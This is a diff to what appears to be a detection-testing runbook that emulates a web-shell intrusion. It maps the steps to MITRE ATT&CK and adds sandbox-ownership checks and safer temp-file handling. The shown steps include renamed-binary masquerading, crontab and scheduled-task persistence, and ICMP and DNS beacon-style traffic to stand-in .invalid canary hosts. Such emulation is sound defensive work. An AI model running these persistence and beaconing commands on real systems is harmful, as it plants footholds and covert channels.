@@ -49,6 +49,7 @@ alert is within the MTTD budget.
 `id: step-01` · identity `www-data` · [`T1505.003`](https://attack.mitre.org/techniques/T1505/003/) · platforms `linux` `windows`
 
 ```bash
+rm -rf /tmp/cortexsim-mp023 && mkdir -m 700 /tmp/cortexsim-mp023 || { echo "sandbox /tmp/cortexsim-mp023 could not be created fresh: something else is at that path" >&2; exit 1; }
 STAGE=/tmp/cortexsim-mp023
 WEBROOT="${WEBROOT:-$STAGE/www}"
 mkdir -p "$WEBROOT" "$STAGE/drop"
@@ -65,6 +66,21 @@ echo cortexsim-mp023-step01-webshells-decoded-and-executed
 **windows**
 
 ```bash
+$sandbox = 'C:\ProgramData\cortexsim-mp023'
+# Windows form of the R2a rule. Whatever is at the path goes (rmdir removes a junction,
+# not its target), then the folder is made WITH its ACL in one call, so no other account
+# can open it in between: SYSTEM, Administrators, this account and a marker ACE no other
+# folder carries. The Get-Acl below refuses anything that was there first; a later step
+# tells this folder from a planted one with the same Get-Acl.
+if (Test-Path -LiteralPath $sandbox) { cmd.exe /c rmdir /s /q "$sandbox" }
+$me = [System.Security.Principal.WindowsIdentity]::GetCurrent().User.Value
+$sd = New-Object System.Security.AccessControl.DirectorySecurity
+$sd.SetSecurityDescriptorSddlForm("D:P(A;OICI;FA;;;SY)(A;OICI;FA;;;BA)(A;OICI;FA;;;$me)(A;;0x1;;;S-1-9-4243-23)", [System.Security.AccessControl.AccessControlSections]::Access)
+$null = [System.IO.Directory]::CreateDirectory($sandbox, $sd)
+$acl = Get-Acl -LiteralPath $sandbox -ErrorAction SilentlyContinue
+$ids = if ($acl) { @($acl.GetAccessRules($true, $true, [System.Security.Principal.SecurityIdentifier]) | ForEach-Object { $_.IdentityReference.Value }) } else { @() }
+if (-not ($acl -and $acl.AreAccessRulesProtected -and (@('S-1-5-18', 'S-1-5-32-544', $me) -contains $acl.GetOwner([System.Security.Principal.SecurityIdentifier]).Value) -and ($ids -contains 'S-1-9-4243-23') -and -not ($ids | Where-Object { $_ -notin 'S-1-5-18', 'S-1-5-32-544', $me, 'S-1-9-4243-23' }))) { Write-Error "sandbox $sandbox could not be created fresh: something else is at that path"; exit 1 }
+if (Get-ChildItem -LiteralPath $sandbox -Force) { Write-Error "sandbox $sandbox is not empty: something else is at that path"; exit 1 }
 $s = 'C:\ProgramData\cortexsim-mp023'
 $w = "$s\wwwroot"
 New-Item -ItemType Directory -Force -Path $w | Out-Null
@@ -87,6 +103,7 @@ cmd.exe /c "whoami & hostname & ver"
 `id: step-02` · identity `www-data` · [`T1036.008`](https://attack.mitre.org/techniques/T1036/008/) · platforms `linux` · descends from `step-01` via `process_lineage`
 
 ```bash
+[ "$(stat -c %F:%u:%a /tmp/cortexsim-mp023 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim-mp023 is missing or not ours: step-01 did not complete" >&2; exit 1; }
 STAGE=/tmp/cortexsim-mp023
 WEBROOT="${WEBROOT:-$STAGE/www}"
 cp "$WEBROOT/Error.aspx" "$STAGE/drop/server.crt"
@@ -104,6 +121,7 @@ echo cortexsim-mp023-step02-webshell-disguised-as-cert-and-pushed
 `id: step-03` · identity `www-data` · [`T1127`](https://attack.mitre.org/techniques/T1127/) · platforms `linux` `windows` · descends from `step-01` via `process_lineage`
 
 ```bash
+[ "$(stat -c %F:%u:%a /tmp/cortexsim-mp023 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim-mp023 is missing or not ours: step-01 did not complete" >&2; exit 1; }
 STAGE=/tmp/cortexsim-mp023
 mkdir -p "$STAGE/ProgramData"
 cp /bin/sh "$STAGE/ProgramData/fontdrvhost"
@@ -118,6 +136,14 @@ echo cortexsim-mp023-step03-renamed-loader-ran-config-ini
 **windows**
 
 ```bash
+$sandbox = 'C:\ProgramData\cortexsim-mp023'
+# One Get-Acl: owned by SYSTEM, Administrators or this account, a protected DACL of only
+# SYSTEM, Administrators, this account and this sandbox's marker. A planted folder fails on
+# its owner, a junction on its owner or its missing marker, so swapping the two cannot pass.
+$me = [System.Security.Principal.WindowsIdentity]::GetCurrent().User.Value
+$acl = Get-Acl -LiteralPath $sandbox -ErrorAction SilentlyContinue
+$ids = if ($acl) { @($acl.GetAccessRules($true, $true, [System.Security.Principal.SecurityIdentifier]) | ForEach-Object { $_.IdentityReference.Value }) } else { @() }
+if (-not ($acl -and $acl.AreAccessRulesProtected -and (@('S-1-5-18', 'S-1-5-32-544', $me) -contains $acl.GetOwner([System.Security.Principal.SecurityIdentifier]).Value) -and ($ids -contains 'S-1-9-4243-23') -and -not ($ids | Where-Object { $_ -notin 'S-1-5-18', 'S-1-5-32-544', $me, 'S-1-9-4243-23' }))) { Write-Error "sandbox $sandbox is missing or not ours: step-01 did not complete"; exit 1 }
 $p = 'C:\ProgramData\cortexsim-mp023'
 New-Item -ItemType Directory -Force -Path $p | Out-Null
 $cdb = @("${env:ProgramFiles(x86)}\Windows Kits\10\Debuggers\x64\cdb.exe", "$env:ProgramFiles\Windows Kits\10\Debuggers\x64\cdb.exe") | Where-Object { Test-Path $_ } | Select-Object -First 1
@@ -138,6 +164,7 @@ else { Copy-Item "$env:SystemRoot\System32\whoami.exe" "$p\fontdrvhost.exe" -For
 `id: step-04` · identity `www-data` · [`T1053.003`](https://attack.mitre.org/techniques/T1053/003/) · platforms `linux` `windows` · descends from `step-03` via `process_lineage`
 
 ```bash
+[ "$(stat -c %F:%u:%a /tmp/cortexsim-mp023 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim-mp023 is missing or not ours: step-01 did not complete" >&2; exit 1; }
 STAGE=/tmp/cortexsim-mp023
 crontab -l > "$STAGE/drop/crontab.before" 2>/dev/null
 ( cat "$STAGE/drop/crontab.before"; echo "@reboot $STAGE/ProgramData/fontdrvhost $STAGE/ProgramData/config.ini # EPolicyManager cortexsim-mp023" ) | crontab -
@@ -150,6 +177,14 @@ echo cortexsim-mp023-step04-epolicymanager-persistence-installed
 **windows**
 
 ```bash
+$sandbox = 'C:\ProgramData\cortexsim-mp023'
+# One Get-Acl: owned by SYSTEM, Administrators or this account, a protected DACL of only
+# SYSTEM, Administrators, this account and this sandbox's marker. A planted folder fails on
+# its owner, a junction on its owner or its missing marker, so swapping the two cannot pass.
+$me = [System.Security.Principal.WindowsIdentity]::GetCurrent().User.Value
+$acl = Get-Acl -LiteralPath $sandbox -ErrorAction SilentlyContinue
+$ids = if ($acl) { @($acl.GetAccessRules($true, $true, [System.Security.Principal.SecurityIdentifier]) | ForEach-Object { $_.IdentityReference.Value }) } else { @() }
+if (-not ($acl -and $acl.AreAccessRulesProtected -and (@('S-1-5-18', 'S-1-5-32-544', $me) -contains $acl.GetOwner([System.Security.Principal.SecurityIdentifier]).Value) -and ($ids -contains 'S-1-9-4243-23') -and -not ($ids | Where-Object { $_ -notin 'S-1-5-18', 'S-1-5-32-544', $me, 'S-1-9-4243-23' }))) { Write-Error "sandbox $sandbox is missing or not ours: step-01 did not complete"; exit 1 }
 # Creating a task under \Microsoft\Windows\AppID needs an elevated beacon; /ru is omitted so the task runs as the beacon's own account.
 schtasks.exe /create /f /tn "Microsoft\Windows\AppID\EPolicyManager" /sc onstart /tr "C:\ProgramData\cortexsim-mp023\fontdrvhost.exe -cf C:\ProgramData\cortexsim-mp023\config.ini C:\Windows\System32\whoami.exe"
 schtasks.exe /query /tn "Microsoft\Windows\AppID\EPolicyManager" /v /fo list
@@ -166,6 +201,7 @@ schtasks.exe /query /tn "Microsoft\Windows\AppID\EPolicyManager" /v /fo list
 `id: step-05` · identity `www-data` · [`T1102`](https://attack.mitre.org/techniques/T1102/) · platforms `linux` `windows` · descends from `step-03` via `process_lineage`
 
 ```bash
+[ "$(stat -c %F:%u:%a /tmp/cortexsim-mp023 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim-mp023 is missing or not ours: step-01 did not complete" >&2; exit 1; }
 STAGE=/tmp/cortexsim-mp023
 mkdir -p "$STAGE/Explorer/UUID"
 printf "%s\n" "graph_refresh_token=CORTEXSIM-INERT-NOT-A-TOKEN" > "$STAGE/Explorer/UUID/7d3c2a10-cortexsim-mp023"
@@ -214,6 +250,7 @@ try { Invoke-WebRequest -UseBasicParsing -TimeoutSec 5 -Method Post -ContentType
 `id: step-06` · identity `www-data` · [`T1095`](https://attack.mitre.org/techniques/T1095/) · platforms `linux` `windows` · descends from `step-05` via `process_lineage`
 
 ```bash
+[ "$(stat -c %F:%u:%a /tmp/cortexsim-mp023 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox /tmp/cortexsim-mp023 is missing or not ours: step-01 did not complete" >&2; exit 1; }
 STAGE=/tmp/cortexsim-mp023
 ping -c 4 -s 512 -p 6d703032332d69636d70 "${STAGE_HOST:-127.0.0.1}" > "$STAGE/drop/icmp.out" 2>&1
 for i in 1 2 3 4 5 6; do dig +short "$(head -c 30 /dev/urandom | base32 | tr -d = | tr A-Z a-z).t.cortexsim-canary.invalid" @${LAB_RESOLVER:-127.0.0.53}; done
@@ -241,12 +278,13 @@ ping.exe -n 4 -l 512 $h
 `id: step-07` · identity `container-runtime` · [`T1071.001`](https://attack.mitre.org/techniques/T1071/001/) · platforms `linux` · descends from `step-05` via `endpoint_network_stitch`
 
 ```bash
+C=$(mktemp -d /tmp/cortexsim.XXXXXX) || exit 1; trap 'rm -rf "$C"' EXIT
 : "${COLLECTOR_URL:=https://collector.cortexsim-canary.invalid/ngfw/eal/events}"
 : "${COLLECTOR_HOST:=collector.cortexsim-canary.invalid}"
 SRC_IP=$(hostname -I | awk '{print $1}')
 SRC_HOST=$(hostname -s)
 SRC_USER=$(id -un www-data 2>/dev/null || id -un)
-cat > /tmp/mp-023-ngfw-eal.yml <<YML
+cat > "$C/mp-023-ngfw-eal.yml" <<YML
 campaign_id: CMP-MP-EAL-023
 name: "Squidoor C2 egress from the run host to published CL-STA-0049 infrastructure"
 authorized_by: "domain-consultant@paloaltonetworks.com"
@@ -294,7 +332,7 @@ steps:
       src_host: "$SRC_HOST"
       src_user: "$SRC_USER"
 YML
-python3 -m scripts.eal_simulator.cli run /tmp/mp-023-ngfw-eal.yml --live
+python3 -m scripts.eal_simulator.cli run "$C/mp-023-ngfw-eal.yml" --live
 echo cortexsim-mp023-step07-ngfw-eal-beacon-emitted
 ```
 
@@ -310,12 +348,13 @@ echo cortexsim-mp023-step07-ngfw-eal-beacon-emitted
 `id: step-08` · identity `container-runtime` · [`T1105`](https://attack.mitre.org/techniques/T1105/) · platforms `linux` · descends from `step-07` via `shared_entity`
 
 ```bash
+C=$(mktemp -d /tmp/cortexsim.XXXXXX) || exit 1; trap 'rm -rf "$C"' EXIT
 : "${COLLECTOR_URL:=https://collector.cortexsim-canary.invalid/ngfw/threat/events}"
 : "${COLLECTOR_HOST:=collector.cortexsim-canary.invalid}"
 SRC_IP=$(hostname -I | awk '{print $1}')
 SRC_HOST=$(hostname -s)
 SRC_USER=$(id -un www-data 2>/dev/null || id -un)
-cat > /tmp/mp-023-ngfw-threat.yml <<YML
+cat > "$C/mp-023-ngfw-threat.yml" <<YML
 campaign_id: CMP-MP-THREAT-023
 name: "Squidoor config.ini WildFire verdict on the run host"
 authorized_by: "domain-consultant@paloaltonetworks.com"
@@ -341,7 +380,7 @@ steps:
       src_user: "$SRC_USER"
       iterations: 1
 YML
-python3 -m scripts.eal_simulator.cli run /tmp/mp-023-ngfw-threat.yml --live
+python3 -m scripts.eal_simulator.cli run "$C/mp-023-ngfw-threat.yml" --live
 echo cortexsim-mp023-step08-ngfw-threat-log-emitted
 ```
 
@@ -366,9 +405,10 @@ echo cortexsim-mp023-step08-ngfw-threat-log-emitted
 
 ```bash
 crontab -u www-data -l 2>/dev/null | grep -v cortexsim-mp023 | crontab -u www-data - || true
-rm -rf /tmp/cortexsim-mp023 /tmp/mp-023-ngfw-eal.yml /tmp/mp-023-ngfw-threat.yml
+rm -rf /tmp/cortexsim-mp023
 schtasks.exe /delete /f /tn "Microsoft\Windows\AppID\EPolicyManager"
-Remove-Item -Recurse -Force -ErrorAction SilentlyContinue C:\ProgramData\cortexsim-mp023, HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\UUID\7d3c2a10-cortexsim-mp023
+cmd.exe /c if exist "C:\ProgramData\cortexsim-mp023" rd /s /q "C:\ProgramData\cortexsim-mp023"
+Remove-Item -Recurse -Force -ErrorAction SilentlyContinue HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\UUID\7d3c2a10-cortexsim-mp023
 echo cortexsim-mp023-cleanup-complete
 ```
 
